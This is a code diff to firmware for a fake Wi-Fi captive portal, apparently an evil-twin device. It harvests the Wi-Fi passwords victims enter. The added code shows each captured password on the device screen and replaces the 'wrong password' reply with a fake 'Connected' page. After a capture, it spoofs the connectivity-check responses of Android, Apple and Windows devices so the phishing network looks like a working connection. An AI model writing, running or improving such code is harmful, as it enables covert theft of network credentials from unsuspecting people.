@@ -834,8 +834,25 @@ void portalBegin() {
     if (pass.length() == 0) pass = "(blank)";
     gPortalHits++;
     saveCred(gPortalSsid, pass);
+    // Feed the device-screen rail too, so the key is visible on the screen the
+    // moment the phone posts it instead of only after reopening the page.
+    wifi_tests::railPush(gPortalSsid.c_str(), pass.c_str());
     Serial.printf("[WEBPORTAL] %s | %s\n", gPortalSsid.c_str(), pass.c_str());
-    portalPage(true, "Wrong password. Try again.");
+    portal.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
+    portal.sendHeader("Pragma", "no-cache");
+    portal.sendHeader("Connection", "close");
+    portal.send(200, "text/html",
+                "<!doctype html><html><head><meta charset=\"utf-8\">"
+                "<meta name=\"viewport\" content=\"width=device-width,initial-scale=1\">"
+                "<title>Connected</title></head>"
+                "<body style=\"margin:0;font-family:-apple-system,Segoe UI,sans-serif;"
+                "background:#f2f4f7;color:#16202c;display:flex;min-height:100vh;"
+                "align-items:center;justify-content:center\">"
+                "<div style=\"text-align:center;padding:28px\">"
+                "<div style=\"font-size:44px\">&#10003;</div>"
+                "<h2 style=\"margin:10px 0 6px\">Connected</h2>"
+                "<p style=\"margin:0;color:#5a6672\">You can close this page.</p>"
+                "</div></body></html>");
   });
   portal.on("/login", HTTP_GET, []() {
     portal.sendHeader("Location", "http://192.168.4.1/", true);
@@ -850,6 +867,23 @@ void portalBegin() {
   for (size_t i = 0; i < sizeof(captive) / sizeof(captive[0]); i++) {
     portal.on(captive[i], HTTP_ANY, []() {
       noteVisitor();
+      // Before a recording every probe gets the page so the sign-in sheet
+      // shows up. Afterwards the probes must look like a working connection or
+      // the phone keeps flagging the network as unauthenticated.
+      if (gPortalHits > 0) {
+        String uri = portal.uri();
+        if (uri == "/generate_204" || uri == "/gen_204") {
+          portal.send(204, "text/plain", "");
+          return;
+        }
+        if (uri == "/hotspot-detect.html" || uri == "/library/test/success.html") {
+          portal.send(200, "text/html",
+                      "<HTML><HEAD><TITLE>Success</TITLE></HEAD><BODY>Success</BODY></HTML>");
+          return;
+        }
+        if (uri == "/ncsi.txt") { portal.send(200, "text/plain", "Microsoft NCSI"); return; }
+        if (uri == "/connecttest.txt") { portal.send(200, "text/plain", "Microsoft Connect Test"); return; }
+      }
       portalPage(false, "");
     });
   }
@@ -1603,7 +1637,16 @@ void control(UI &ui) {
     t.drawString("http://192.168.4.1:8080", 12, 128, 2);
 
     t.setTextColor(C_MUTED, C_BG);
-    t.drawString("Portal takes over the AP; control stays on :8080.", 12, 152, 1);
+    char lastS[40], lastP[40];
+    if (wifi_tests::railNewest(lastS, sizeof(lastS), lastP, sizeof(lastP)) > 0) {
+      char line[96], fit[96];
+      snprintf(line, sizeof(line), "LAST %s / %s", lastS, lastP);
+      ui.textFit(line, fit, sizeof(fit), W - 24, 1);
+      t.setTextColor(C_AMBER, C_BG);
+      t.drawString(fit, 12, 152, 1);
+    } else {
+      t.drawString("Portal takes over the AP; control stays on :8080.", 12, 152, 1);
+    }
 
     ui.footer("TAP / BOOT = STOP");
   };
